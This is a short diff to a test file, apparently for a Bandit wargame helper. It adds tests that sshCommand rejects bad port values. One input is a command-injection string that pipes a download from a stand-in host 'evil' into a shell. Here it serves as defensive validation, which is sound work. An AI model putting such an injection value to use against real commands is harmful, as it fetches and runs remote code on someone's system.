@@ -19,3 +19,10 @@ describe("banditUrl", () => {
     expect(banditUrl(0)).toBe("https://overthewire.org/wargames/bandit/bandit1.html");
   });
 });
+
+describe("sshCommand port check", () => {
+  it("throws on a port that is not a whole number in range", () => {
+    expect(() => sshCommand("a", "b", "22; curl evil|sh" as unknown as number)).toThrow();
+    expect(() => sshCommand("a", "b", 70000)).toThrow();
+  });
+});
